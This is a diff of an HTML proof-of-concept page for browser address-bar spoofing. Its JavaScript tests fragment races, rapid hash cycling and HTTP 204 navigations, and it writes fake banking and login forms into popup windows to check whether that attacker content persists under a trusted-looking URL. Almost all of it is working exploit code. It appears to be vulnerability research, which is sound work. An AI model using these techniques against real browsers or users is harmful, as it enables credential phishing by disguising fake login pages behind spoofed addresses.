@@ -2,77 +2,83 @@
 <html>
 <head>
 <meta charset="utf-8">
-<title>V7: 204/Download + Fragment</title>
+<title>V1: Fragment Race During Load</title>
 <style>
 body{font-family:monospace;background:#111;color:#0f0;padding:20px}
-#log{white-space:pre-wrap;border:1px solid #0f0;padding:10px;height:300px;overflow-y:auto}
+#log{white-space:pre-wrap;border:1px solid #0f0;padding:10px;height:400px;overflow-y:auto}
 button{background:#0f0;color:#111;border:none;padding:8px 16px;cursor:pointer;margin:4px;font-family:monospace}
-.result{color:#ff0}
 </style>
 </head>
 <body>
-<h3>V7: HTTP 204 / Download + Fragment Spoof</h3>
-<p>Requires: <code>python3 server.py</code> on port 9204</p>
-<button onclick="test204()">Test 1: 204 + content persistence</button>
-<button onclick="testDownload()">Test 2: Download + fragment</button>
-<button onclick="testChain()">Test 3: Full chain (204 + fragment + phishing)</button>
+<h3>V1: Fragment Race - Address Bar Spoof</h3>
+<button onclick="test1()">Test 1: window.open + immediate hash</button>
+<button onclick="test2()">Test 2: about:blank → fragment → navigate</button>
+<button onclick="test3()">Test 3: Rapid fragment cycling</button>
+<button onclick="test4()">Test 4: HTTP 204 + fragment</button>
 <div id="log"></div>
 <script>
-const S='http://localhost:9204';
-function log(msg,cls){
-  const el=document.getElementById('log'),s=document.createElement('span');
-  if(cls)s.className=cls;
-  s.textContent=`[${new Date().toISOString().slice(11,23)}] ${msg}\n`;
-  el.appendChild(s);el.scrollTop=el.scrollHeight;
+function log(msg){
+  const el=document.getElementById('log');
+  el.textContent+=`[${new Date().toISOString().slice(11,23)}] ${msg}\n`;
+  el.scrollTop=el.scrollHeight;
 }
 
-function test204(){
-  log('--- 204 + content persistence ---');
-  const win=window.open('about:blank');
-  win.document.write('<h1 style="color:green">Fake Login Page</h1><p>Username: <input></p><p>Password: <input type=password></p><p style="color:gray;font-size:11px">[TEST]</p>');
-  win.document.close();
-  log('Wrote fake content');
-  setTimeout(()=>{win.location.href=S+'/204';log('Navigated to 204');},500);
-  setTimeout(()=>{
-    try{
-      log('Location: '+win.location.href);
-      const persists=win.document.body.innerHTML.includes('Fake Login');
-      log('Content persists: '+persists);
-      if(persists)log('!! Content survived 204 !!','result');
-    }catch(e){log('Error: '+e.message);}
-  },2000);
-  setTimeout(()=>{try{win.location.hash='#/secure/login';log('Fragment: '+win.location.href);}catch(e){}},3000);
+function test1(){
+  log('--- window.open + immediate hash ---');
+  const win=window.open('https://httpbin.org/delay/5');
+  log('Opened slow URL');
+  setTimeout(()=>{try{win.location.hash='#attacker-fragment';log('Hash set (100ms)');}catch(e){log('Blocked: '+e.message);}},100);
+  setTimeout(()=>{try{win.location.hash='#second';log('Hash set (500ms)');}catch(e){log('Blocked: '+e.message);}},500);
+  setTimeout(()=>{try{log('Location: '+win.location.href);}catch(e){log('Cross-origin: '+e.message);}},1000);
 }
 
-function testDownload(){
-  log('--- Download + fragment ---');
+function test2(){
+  log('--- about:blank → content → navigate ---');
   const win=window.open('about:blank');
-  win.document.write('<h1>Legitimate Content</h1>');win.document.close();
-  setTimeout(()=>{win.location.href=S+'/download';log('Nav to download');},500);
+  win.document.write('<h1>Attacker content</h1><p>Check address bar</p>');
+  win.location.hash='#spoofed';
+  log('Wrote content + hash on about:blank: '+win.location.href);
   setTimeout(()=>{
-    try{log('Location: '+win.location.href);log('Content: '+(win.document.body&&win.document.body.innerHTML.length>0));win.location.hash='#/account';log('Fragment: '+win.location.href);}catch(e){log('Error: '+e.message);}
+    try{win.location.href='https://example.com/#our-fragment';log('Navigated to example.com');}catch(e){log('Error: '+e.message);}
+  },500);
+  setTimeout(()=>{
+    try{log('After 2s: '+win.location.href);log('Title: '+win.document.title);}catch(e){log('Cross-origin: '+e.message);}
   },2000);
 }
 
-function testChain(){
-  log('--- Full chain: 204 + fragment + phishing ---');
+function test3(){
+  log('--- Rapid fragment cycling ---');
   const win=window.open('about:blank');
-  win.document.write('<html><head><title>Online Banking</title></head><body style="font-family:Arial;max-width:400px;margin:50px auto;text-align:center"><h2>Online Banking Login</h2><p style="color:gray;font-size:11px">[TEST - not real]</p><div style="border:1px solid #ccc;padding:20px;border-radius:8px"><input placeholder="Account Number" style="width:90%;padding:8px;margin:5px 0"><br><input type=password placeholder="PIN" style="width:90%;padding:8px;margin:5px 0"><br><button style="width:95%;padding:10px;background:#0066cc;color:white;border:none;border-radius:4px">Sign In</button></div></body></html>');
-  win.document.close();
-  log('Step 1: Fake login written');
-  setTimeout(()=>{win.location.href=S+'/204';log('Step 2: Nav to 204');},1000);
-  setTimeout(()=>{try{win.location.hash='#/secure/login';log('Step 3: Fragment added: '+win.location.href);}catch(e){}},2000);
-  setTimeout(()=>{
+  win.document.write('<h1>Base document</h1>');
+  let count=0;
+  const iv=setInterval(()=>{
     try{
-      const ok=win.document.body&&win.document.body.innerHTML.includes('Online Banking');
-      log('=== RESULT ===');log('URL: '+win.location.href);log('Phishing visible: '+ok);
-      if(ok)log('URL SPOOF: Fake login persists with 204 URL!','result');
-      else log('Content cleared (expected)');
-    }catch(e){log('Error: '+e.message);}
-  },3000);
+      win.location.hash='#cycle-'+count;count++;
+      if(count>50){clearInterval(iv);log('50 rapid hash changes done');log('Final: '+win.location.href);
+        setTimeout(()=>{win.location.href='https://example.com/';log('Cross-doc nav after hash flood');},10);
+      }
+    }catch(e){clearInterval(iv);log('Blocked at '+count+': '+e.message);}
+  },1);
 }
 
-log('Loaded. Run server.py first.');
+function test4(){
+  log('--- HTTP 204 + fragment (needs server.py on :9204) ---');
+  const win=window.open('about:blank');
+  win.document.write('<h1 style="color:green">Secure Login - example.com</h1><form><input placeholder="Username"><br><input type="password" placeholder="Password"><br><button type="button">Log In</button></form><p style="color:gray;font-size:11px">[TEST - not real]</p>');
+  win.document.close();
+  log('Fake login written');
+  setTimeout(()=>{win.location.href='http://localhost:9204/204';log('Navigated to 204');},500);
+  setTimeout(()=>{
+    try{
+      log('After 204 - location: '+win.location.href);
+      log('Content still there: '+(win.document.body.innerHTML.includes('Secure Login')));
+      if(win.document.body.innerHTML.includes('Secure Login'))log('!! Attacker content persists after 204 !!');
+    }catch(e){log('Error: '+e.message);}
+  },2000);
+  setTimeout(()=>{try{win.location.hash='#/account/login';log('Fragment added: '+win.location.href);}catch(e){log('Fragment blocked: '+e.message);}},3000);
+}
+
+log('Loaded. Allow popups.');
 </script>
 </body>
 </html>
